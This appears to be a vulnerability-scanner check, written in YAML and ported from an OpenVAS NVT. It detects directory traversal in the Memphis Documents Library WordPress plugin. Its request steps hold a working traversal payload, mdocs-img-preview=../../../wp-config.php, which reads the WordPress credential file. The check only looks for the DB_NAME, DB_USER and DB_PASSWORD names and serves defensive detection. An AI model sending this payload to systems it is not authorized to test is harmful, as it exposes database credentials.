@@ -1,0 +1,99 @@
+# Memphis Documents Library (WordPress plugin) — directory traversal through mdocs-img-preview
+#
+# The mdocs-img-preview parameter of the /mdocs-posts/ page of the Memphis Documents Library plugin is used as a file
+# path without being confined to the upload directory, so ../ sequences read any file the web server can read (the
+# WordPress configuration, for instance).
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests sent verbatim over a raw socket, an HTTP client would
+# normalise the ../). For each of the web root, /wordpress, /blog and /wp:
+#   1. Control: {dir}/mdocs-posts/?mdocs-img-preview=../../../<random>.php (a file that does not exist) must NOT return
+#      the configuration constants; an unanswered control skips the directory.
+#   2. GET {dir}/mdocs-posts/?mdocs-img-preview=../../../wp-config.php must return DB_NAME, DB_USER and DB_PASSWORD
+#      together. Only the presence of the three constant names is recorded, never the values.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_wordpress_memphis_document_library_dir_trav_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control, so a server returning a canned page for every name is discarded.
+uid: 5c2db0cb-3fc5-4185-bafb-20ac97267630
+name: "Memphis Documents Library mdocs-img-preview directory traversal"
+description: |
+  Detects the directory traversal in the Memphis Documents Library WordPress plugin (mdocs-img-preview parameter).
+
+  For the web root and the /wordpress, /blog and /wp directories, the test requests /mdocs-posts/ with a ../ path
+  to a file that does not exist as a control, then with a ../ path to wp-config.php. The finding is reported when only
+  the second reply carries the DB_NAME, DB_USER and DB_PASSWORD constant names, showing that a file outside the
+  plugin directory was read. The test only reads files and records none of the configuration values.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, memphis-documents-library, directory-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "OpenVAS/Greenbone NASL 2016/gb_wordpress_memphis_document_library_dir_trav_vuln.nasl (GPL-2.0-only)"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ w: "noctis" + rand_hex(8) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/blog", "/wp"]
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/mdocs-posts/?mdocs-img-preview=../../../{{g.w}}.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-config
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    send: "GET {{dir}}/mdocs-posts/?mdocs-img-preview=../../../wp-config.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: hit
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit_cfg = |r| {
+        let b = body.call(r);
+        stridx(b, "DB_NAME") >= 0 && stridx(b, "DB_USER") >= 0 && stridx(b, "DB_PASSWORD") >= 0
+      };
+      #{ ok: hit_cfg.call(hit) && !hit_cfg.call(ctl) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Memphis Documents Library mdocs-img-preview directory traversal"
+        description: "{{dir}}/mdocs-posts/ read a file outside the plugin directory through a ../ path in mdocs-img-preview (the WordPress configuration constants DB_NAME, DB_USER and DB_PASSWORD came back), while a path to a file that does not exist returned none: any file readable by the web server can be disclosed."
+        remediation: "Update the Memphis Documents Library plugin to a release that validates mdocs-img-preview, or remove the plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/mdocs-posts/?mdocs-img-preview=../../../wp-config.php on port {{port}} returned the configuration constant names DB_NAME, DB_USER and DB_PASSWORD; a nonexistent file did not"
+      stop: true
